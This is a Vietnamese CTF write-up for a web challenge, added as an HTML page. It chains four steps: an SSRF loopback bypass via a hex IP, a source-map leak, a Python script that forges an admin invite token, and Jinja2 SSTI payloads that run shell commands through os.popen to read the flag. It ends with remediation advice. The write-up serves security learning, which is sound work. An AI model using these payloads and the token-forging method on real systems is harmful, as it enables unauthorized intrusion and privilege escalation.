@@ -1,0 +1,334 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>ThinkMore | Hoang Ngoc Lam</title>
+  <meta name="description" content="Nối SSRF bypass, source-map disclosure và forged invite token thành quyền admin, sau đó khai thác Jinja2 SSTI đọc flag.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web</span></div>
+      <h1>ThinkMore</h1>
+      <p class="article-summary">Nối SSRF bypass, source-map disclosure và forged invite token thành quyền admin, sau đó khai thác Jinja2 SSTI đọc flag.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>20 phút</span>
+        <span>484 điểm</span>
+        <span>Hoàn tất</span>
+      </div>
+      <div class="skill-tags"><span>SSRF</span><span>Source map</span><span>Token forgery</span><span>Jinja2 SSTI</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><p><strong>Category:</strong> Web<br><strong>Challenge:</strong> ThinkMore<br><strong>Điểm:</strong> 484<br><strong>Mục tiêu:</strong> phân tích luồng hoạt động của Vendor Review Portal, nối nhiều lỗi nhỏ thành chuỗi khai thác hoàn chỉnh.<br><strong>Flag:</strong> <code>LYKNCTF{372034f94bac4a11b84aa180e9da8f88}</code></p>
+<blockquote>
+<p>Bài viết này chỉ mô tả lại quá trình giải trong môi trường CTF được cấp quyền. Không áp dụng các kỹ thuật này lên hệ thống thật khi chưa được phép.</p>
+</blockquote>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_01_7d4a98ae.png" alt="Challenge info"></p>
+<h2 id="1-tom-tat-huong-giai">1. Tóm tắt hướng giải</h2>
+<p>Luồng khai thác cuối cùng:</p>
+<pre><code class="language-text">Recon giao diện + JS
+  ↓
+Xác nhận app có template rendering qua /profile
+  ↓
+Tìm /mirror nhận logo_url và server fetch URL
+  ↓
+SSRF tới renderer nội bộ qua bypass loopback bằng 0x7f000001
+  ↓
+Đọc debug info + source map nội bộ
+  ↓
+Source map lộ /invite/accept và thuật toán tạo invite token
+  ↓
+Forge token admin/backoffice
+  ↓
+Truy cập /admin
+  ↓
+Sửa Billing Template và render bằng Jinja2 worker
+  ↓
+Jinja2 SSTI → đọc /flag.txt
+</code></pre>
+<p>Điểm hay của bài là không có một payload “thần kỳ” từ đầu. Mình phải đọc từng tín hiệu nhỏ trong ứng dụng rồi nối chúng lại.</p>
+<hr>
+<h2 id="2-recon-ban-dau">2. Recon ban đầu</h2>
+<p>Ứng dụng là <strong>Vendor Review Portal</strong>, có các trang login/register, dashboard, profile và chức năng mirror vendor logo.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_02_74c388cc.png" alt="Login page"></p>
+<p>Sau khi đăng ký và đăng nhập, dashboard cho biết user hiện tại có role <code>user</code>. Phần quan trọng nằm ở dòng mô tả vendor queue:</p>
+<pre><code class="language-text">Cached previews are stored as text responses for review.
+Remote warm-up jobs are delegated to a separate renderer worker.
+</code></pre>
+<p>Câu này cho thấy app có một worker nội bộ làm nhiệm vụ fetch/render nội dung preview.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_04_6826d2eb.png" alt="Dashboard user"></p>
+<p>Header HTTP cũng lộ thông tin release:</p>
+<pre><code class="language-http">X-Release: review-2026.04-teamA
+Set-Cookie: PHPSESSID=...
+</code></pre>
+<p><code>X-Release</code> về sau được dùng trong công thức ký invite token.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_07_05757073.png" alt="HTTP headers"></p>
+<hr>
+<h2 id="3-doc-javascript-filter-phia-client-khong-phai-bao-mat-that">3. Đọc JavaScript: filter phía client không phải bảo mật thật</h2>
+<p>Trong <code>/assets/app.js</code>, có đoạn chặn các cú pháp template như:</p>
+<pre><code class="language-js">if (value.includes(&#39;{{&#39;) || value.includes(&#39;{%&#39;) || value.includes(&#39;{#&#39;) || value.includes(&#39;%}&#39;)) {
+    event.preventDefault();
+    warning.hidden = false;
+    warning.textContent = &#39;The browser editor blocked protected placeholder syntax.&#39;;
+}
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_03_6f4ddea6.png" alt="app.js client side filter"></p>
+<p>Điều này là hint rất lớn: app có nơi render template. Nhưng filter này chỉ chạy ở browser, nên request gửi bằng Burp hoặc curl vẫn bypass được.</p>
+<p>Bài học: <strong>validation phía client chỉ hỗ trợ UX, không thể xem là cơ chế bảo mật.</strong></p>
+<hr>
+<h2 id="4-enum-route-dung-cach">4. Enum route đúng cách</h2>
+<p>Ban đầu scan vào <code>/login</code> không hiệu quả vì nó chỉ fuzz dưới nhánh <code>/login/...</code>.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_05_4967632e.png" alt="Dirsearch sai hướng"></p>
+<p>Sau khi đăng nhập và dùng cookie hợp lệ, enum từ gốc <code>/</code> tìm được các route quan trọng:</p>
+<pre><code class="language-text">/profile
+/mirror
+/admin
+/dashboard
+/router.php
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_08_4282de63.png" alt="ffuf authenticated"></p>
+<p><code>/router.php</code> trả body rỗng nhưng tồn tại, gợi ý app dùng front-controller/router kiểu PHP.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_06_c96202a7.png" alt="router.php"></p>
+<hr>
+<h2 id="5-xac-nhan-ssti-surface-o-profile">5. Xác nhận SSTI surface ở profile</h2>
+<p>Form <code>/profile</code> cho phép đổi username. Dùng payload nhẹ:</p>
+<pre><code class="language-text">{{7*7}}
+</code></pre>
+<p>Gửi bằng curl/Burp rồi quay lại dashboard:</p>
+<pre><code class="language-html">&lt;h1&gt;Hello, 49&lt;/h1&gt;
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_14_6fe445b3.png" alt="Hello 49"></p>
+<p>Kết quả này xác nhận server đang render username qua một template expression. Tuy nhiên surface này chỉ là bước nhận diện engine/ý tưởng, chưa đủ để ra flag.</p>
+<hr>
+<h2 id="6-phan-tich-mirror-entry-point-ssrf">6. Phân tích /mirror: entry point SSRF</h2>
+<p>Trang <code>/mirror</code> có form:</p>
+<pre><code class="language-text">name
+logo_url
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_10_b3e36f06.png" alt="Mirror form"></p>
+<p>Khi gửi URL hợp lệ, server fetch URL đó rồi lưu kết quả vào cached preview. Điều này đúng với mô tả trên dashboard về “Remote warm-up jobs”.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_15_3689d1aa.png" alt="Cached preview"></p>
+<p>Ban đầu thử các URL loopback phổ biến như <code>127.0.0.1</code>, <code>localhost</code>, <code>127.1</code> bị reject. Nhưng filter này không chuẩn hóa toàn bộ biểu diễn IP. Dùng dạng hex của loopback:</p>
+<pre><code class="language-text">http://0x7f000001:5000/
+</code></pre>
+<p>thì chạm được renderer nội bộ.</p>
+<hr>
+<h2 id="7-internal-renderer-debug-leak">7. Internal renderer debug leak</h2>
+<p>Khi SSRF tới renderer nội bộ port 5000, response lộ các biến debug:</p>
+<pre><code class="language-text">TEAM_SLUG=vrp-alpha
+INVITE_KEY_PART=renderer-preview-seed
+BUILD_LABEL=invoice-renderer-debug
+INSTANCE_SEED=&lt;instance_seed&gt;
+DEBUG_ASSET=/static/internal-app.js.map
+</code></pre>
+<p>Đây là pivot quan trọng. Nó cho biết có file source map nội bộ:</p>
+<pre><code class="language-text">/static/internal-app.js.map
+</code></pre>
+<hr>
+<h2 id="8-source-map-lo-route-an-va-cong-thuc-tao-token">8. Source map lộ route ẩn và công thức tạo token</h2>
+<p>Fetch tiếp source map qua SSRF:</p>
+<pre><code class="language-text">http://0x7f000001:5000/static/internal-app.js.map
+</code></pre>
+<p>Trong source map có logic:</p>
+<pre><code class="language-js">const hiddenRoute = &#39;/invite/accept&#39;;
+const requiredScope = &#39;backoffice&#39;;
+const requiredRole = &#39;admin&#39;;
+
+function deriveSecret(inviteKeyPart, teamSlug, release, instanceSeed) {
+  return sha256(`${inviteKeyPart}:${teamSlug}:${release}:${instanceSeed}`);
+}
+</code></pre>
+<p>Source map cũng mô tả payload token cần có:</p>
+<pre><code class="language-json">{
+  &quot;email&quot;: &quot;test@gmail.com&quot;,
+  &quot;exp&quot;: 1783436246,
+  &quot;role&quot;: &quot;admin&quot;,
+  &quot;scope&quot;: &quot;backoffice&quot;,
+  &quot;team&quot;: &quot;vrp-alpha&quot;
+}
+</code></pre>
+<p>Tức là muốn vào admin, cần tạo invite token hợp lệ cho email hiện tại.</p>
+<hr>
+<h2 id="9-forge-invite-token-admin">9. Forge invite token admin</h2>
+<p>Các thành phần đã có:</p>
+<pre><code class="language-text">email           = test@gmail.com
+teamSlug        = vrp-alpha
+inviteKeyPart   = renderer-preview-seed
+release         = review-2026.04-teamA
+instanceSeed    = lấy từ debug endpoint
+role            = admin
+scope           = backoffice
+</code></pre>
+<p>Điểm mình bị vấp một lần: HMAC key phải là <strong>raw digest</strong> của SHA-256, không phải chuỗi hex digest.</p>
+<p>Python tạo token:</p>
+<pre><code class="language-python">import json, base64, hashlib, hmac, time
+
+email = &quot;test@gmail.com&quot;
+team_slug = &quot;vrp-alpha&quot;
+invite_key_part = &quot;renderer-preview-seed&quot;
+release = &quot;review-2026.04-teamA&quot;
+instance_seed = &quot;&lt;INSTANCE_SEED_TU_DEBUG&gt;&quot;
+
+payload = {
+    &quot;email&quot;: email,
+    &quot;exp&quot;: int(time.time()) + 3600,
+    &quot;role&quot;: &quot;admin&quot;,
+    &quot;scope&quot;: &quot;backoffice&quot;,
+    &quot;team&quot;: team_slug,
+}
+
+canonical = json.dumps(
+    {k: payload[k] for k in sorted(payload)},
+    separators=(&quot;,&quot;, &quot;:&quot;),
+)
+encoded = base64.urlsafe_b64encode(canonical.encode()).decode().rstrip(&quot;=&quot;)
+
+secret_raw = hashlib.sha256(
+    f&quot;{invite_key_part}:{team_slug}:{release}:{instance_seed}&quot;.encode()
+).digest()
+
+sig = hmac.new(secret_raw, canonical.encode(), hashlib.sha256).hexdigest()
+print(encoded + &quot;.&quot; + sig)
+</code></pre>
+<p>Gửi token:</p>
+<pre><code class="language-bash">curl -i -s -b jar.txt -c jar.txt -X POST &quot;$BASE/invite/accept&quot; \
+  --data-urlencode &quot;token=$TOKEN&quot;
+</code></pre>
+<p>Nếu đúng, server redirect:</p>
+<pre><code class="language-http">Location: /admin
+</code></pre>
+<p>Sau đó vào được trang admin.</p>
+<hr>
+<h2 id="10-admin-billing-template">10. Admin Billing Template</h2>
+<p>Trang <code>/admin</code> có chức năng sửa billing template và generate preview:</p>
+<pre><code class="language-text">/admin/billing/template
+/admin/billing/preview
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_29_d9585e19.png" alt="Admin Billing"></p>
+<p>Trang ghi rõ:</p>
+<pre><code class="language-text">Template changes are stored by the PHP frontend and rendered by the internal invoice worker during preview.
+Available context fields: customer_name, reviewer_name, amount.
+</code></pre>
+<p>Test payload:</p>
+<pre><code class="language-text">CN={{customer_name}} RN={{reviewer_name}} AM={{amount}} M={{7*7}}
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">CN=Cedar Supplies RN=test AM=1480 M=49
+</code></pre>
+<p>Vậy admin billing preview là SSTI thật, được render bởi worker nội bộ.</p>
+<hr>
+<h2 id="11-xac-dinh-engine-la-jinja2">11. Xác định engine là Jinja2</h2>
+<p>Các test sau hoạt động:</p>
+<pre><code class="language-text">{{&quot;abc&quot;}}          → abc
+{{customer_name|upper}} → CEDAR SUPPLIES
+{{[1,2,3]|length}} → 3
+{{cycler}}         → &lt;class &#39;jinja2.utils.Cycler&#39;&gt;
+{{namespace}}      → &lt;class &#39;jinja2.utils.Namespace&#39;&gt;
+</code></pre>
+<p><code>cycler</code> và <code>namespace</code> là dấu hiệu rất rõ của <strong>Jinja2</strong>.</p>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_20_4a8449ed.png" alt="Jinja2 tests"></p>
+<hr>
+<h2 id="12-doc-flag-qua-jinja2-ssti-trong-worker">12. Đọc flag qua Jinja2 SSTI trong worker</h2>
+<p>Kiểm tra quyền thực thi trong môi trường CTF:</p>
+<pre><code class="language-jinja2">{{cycler.__init__.__globals__.os.popen(&#39;id&#39;).read()}}
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">uid=0(root) gid=0(root) groups=0(root)
+</code></pre>
+<p>Sau đó tìm vị trí flag:</p>
+<pre><code class="language-jinja2">{{cycler.__init__.__globals__.os.popen(&#39;find / -name *flag* 2&gt;/dev/null&#39;).read()}}
+</code></pre>
+<p>Tìm được:</p>
+<pre><code class="language-text">/flag.txt
+</code></pre>
+<p>Payload cuối:</p>
+<pre><code class="language-jinja2">{{cycler.__init__.__globals__.os.popen(&#39;cat /flag.txt&#39;).read()}}
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">LYKNCTF{372034f94bac4a11b84aa180e9da8f88}
+</code></pre>
+<hr>
+<h2 id="13-chuoi-loi-bao-mat-trong-bai">13. Chuỗi lỗi bảo mật trong bài</h2>
+<p>Bài này không chỉ có một lỗi. Nó là một chain:</p>
+<pre><code class="language-text">1. Client-side filter có thể bypass.
+2. /profile render input bằng template.
+3. /mirror cho server fetch URL do user nhập.
+4. SSRF filter block loopback không đầy đủ.
+5. Renderer nội bộ bật debug endpoint.
+6. Source map nội bộ lộ route và thuật toán token.
+7. Invite token tự forge được khi biết secret.
+8. Admin billing template render bằng Jinja2 không sandbox.
+9. Worker có quyền cao và đọc được /flag.txt.
+</code></pre>
+<p>Điểm mình thích nhất ở bài này là nó dạy tư duy:</p>
+<pre><code class="language-text">Đừng chỉ hỏi “payload là gì?”
+Hãy hỏi “input này đi tới service nào, được xử lý bởi ai, và output nằm ở đâu?”
+</code></pre>
+<hr>
+<h2 id="14-cach-va-neu-day-la-he-thong-that">14. Cách vá nếu đây là hệ thống thật</h2>
+<p>Một số hướng phòng thủ:</p>
+<ul>
+<li>Không render trực tiếp input người dùng như template.</li>
+<li>Nếu bắt buộc dùng template động, dùng sandbox nghiêm ngặt và allowlist biến/hàm.</li>
+<li>Không deploy source map/debug endpoint ở production.</li>
+<li>Invite token phải dùng secret server-side không lộ qua client/debug.</li>
+<li>Không tin role/scope nếu token có thể tự ký hoặc lộ công thức ký.</li>
+<li>Với SSRF, cần normalize URL/IP trước khi allow/block.</li>
+<li>Chặn toàn bộ private network, loopback, link-local, metadata IP.</li>
+<li>Renderer worker nên chạy quyền thấp, không mount flag/secret nếu không cần.</li>
+<li>Tách network giữa frontend và internal service bằng policy rõ ràng.</li>
+</ul>
+<hr>
+<h2 id="15-ghi-chu-portfolio-intern-pentest">15. Ghi chú portfolio intern pentest</h2>
+<p>Khi đưa bài này vào blog xin intern pentest, mình nên nhấn mạnh các kỹ năng thể hiện được:</p>
+<pre><code class="language-text">- Recon từ UI, HTTP header, JS và route behavior.
+- Đọc hint kỹ thay vì brute force mù.
+- Phân tích client-side validation và server-side behavior.
+- Tìm và khai thác SSRF trong môi trường CTF.
+- Hiểu cách source map/debug leak làm lộ logic bảo mật.
+- Tự dựng payload ký token theo logic reverse được.
+- Xác định template engine và khai thác SSTI trong lab.
+- Biết rút ra khuyến nghị phòng thủ sau khai thác.
+</code></pre>
+<p>Một câu mô tả ngắn có thể dùng trong CV/blog:</p>
+<blockquote>
+<p>Solved a multi-stage web CTF challenge by chaining authenticated recon, SSRF to an internal renderer, source-map secret leakage, forged invite-token privilege escalation, and Jinja2 SSTI in an invoice preview worker to retrieve the flag.</p>
+</blockquote>
+<hr>
+<h2 id="16-phu-luc-anh">16. Phụ lục ảnh</h2>
+<p>Toàn bộ ảnh gốc và ảnh bằng chứng nằm trong thư mục:</p>
+<pre><code class="language-text">assets/images/
+</code></pre>
+<p>Xem danh sách đầy đủ tại:</p>
+<pre><code class="language-text">IMAGES_GALLERY.md
+</code></pre>
+<p><img src="../../../static/img/lyknctf/thinkmore/assets/images/screenshot_index_contact_sheet.png" alt="Contact sheet"></p>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-tom-tat-huong-giai">1. Tóm tắt hướng giải</a></li><li class="toc-level-2"><a href="#2-recon-ban-dau">2. Recon ban đầu</a></li><li class="toc-level-2"><a href="#3-doc-javascript-filter-phia-client-khong-phai-bao-mat-that">3. Đọc JavaScript: filter phía client không phải bảo mật thật</a></li><li class="toc-level-2"><a href="#4-enum-route-dung-cach">4. Enum route đúng cách</a></li><li class="toc-level-2"><a href="#5-xac-nhan-ssti-surface-o-profile">5. Xác nhận SSTI surface ở profile</a></li><li class="toc-level-2"><a href="#6-phan-tich-mirror-entry-point-ssrf">6. Phân tích /mirror: entry point SSRF</a></li><li class="toc-level-2"><a href="#7-internal-renderer-debug-leak">7. Internal renderer debug leak</a></li><li class="toc-level-2"><a href="#8-source-map-lo-route-an-va-cong-thuc-tao-token">8. Source map lộ route ẩn và công thức tạo token</a></li><li class="toc-level-2"><a href="#9-forge-invite-token-admin">9. Forge invite token admin</a></li><li class="toc-level-2"><a href="#10-admin-billing-template">10. Admin Billing Template</a></li><li class="toc-level-2"><a href="#11-xac-dinh-engine-la-jinja2">11. Xác định engine là Jinja2</a></li><li class="toc-level-2"><a href="#12-doc-flag-qua-jinja2-ssti-trong-worker">12. Đọc flag qua Jinja2 SSTI trong worker</a></li><li class="toc-level-2"><a href="#13-chuoi-loi-bao-mat-trong-bai">13. Chuỗi lỗi bảo mật trong bài</a></li><li class="toc-level-2"><a href="#14-cach-va-neu-day-la-he-thong-that">14. Cách vá nếu đây là hệ thống thật</a></li><li class="toc-level-2"><a href="#15-ghi-chu-portfolio-intern-pentest">15. Ghi chú portfolio intern pentest</a></li><li class="toc-level-2"><a href="#16-phu-luc-anh">16. Phụ lục ảnh</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
